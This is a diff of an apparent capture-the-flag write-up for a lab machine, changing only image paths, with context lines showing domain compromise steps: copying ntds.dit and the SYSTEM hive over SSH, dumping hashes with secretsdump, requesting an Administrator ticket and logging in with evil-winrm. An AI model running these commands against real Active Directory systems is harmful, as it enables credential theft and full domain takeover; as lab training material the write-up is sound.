@@ -510,7 +510,7 @@ ssh svc_backup@10.129.232.130 -p 2222 -i id_rsa
 
 The `/mnt/c/IT/Third-Line Support/Backups` directory is now accessible. It contains both registry and Active Directory backups.
 
-<figure><img src="../../.gitbook/assets/image (14).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (14) (1).png" alt=""><figcaption></figcaption></figure>
 
 The registry backup contains the `SYSTEM` hive:
 
@@ -528,7 +528,7 @@ The Active Directory backup contains `ntds.dit`:
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Download both files:
 
@@ -540,7 +540,7 @@ scp -P 2222 -i id_rsa 'svc_backup@10.129.232.130:/mnt/c/IT/Third-Line Support/Ba
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (2) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (2) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Extract the account hashes:
 
@@ -552,7 +552,7 @@ secretsdump -ntds ntds.dit -system SYSTEM local
 
 This reveals the Administrator NTLM hash.
 
-<figure><img src="../../.gitbook/assets/image (3) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (3) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Request an Administrator TGT using the hash:
 
@@ -576,8 +576,8 @@ evil-winrm -i dc.voleur.htb -u Administrator -r voleur.htb -k Administrator.ccac
 ```
 {% endcode %}
 
-<figure><img src="../../.gitbook/assets/image (4) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (4) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Retrieve the root flag:
 
-<figure><img src="../../.gitbook/assets/image (5) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (5) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
